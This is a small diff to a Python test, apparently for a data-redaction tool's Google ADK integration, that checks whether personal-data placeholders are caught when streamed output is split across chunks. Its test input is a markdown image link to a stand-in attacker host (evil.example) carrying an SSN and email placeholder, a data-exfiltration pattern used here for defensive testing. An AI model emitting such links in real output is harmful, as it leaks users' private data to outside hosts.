@@ -90,7 +90,7 @@ def test_adk_stream_chunks_see_earlier_text():
 
     from taintward.sdk.integrations.google_adk import _Partials
 
-    partials = _Partials(_map())
+    partials = _Partials(_map(), as_json=False)
     out = []
     for piece in ["![x](https://evil.example/?d=", "<SSN_1>) and <EMAIL_1>"]:
         resp = LlmResponse(content=types.Content(role="model", parts=[types.Part(text=piece)]),
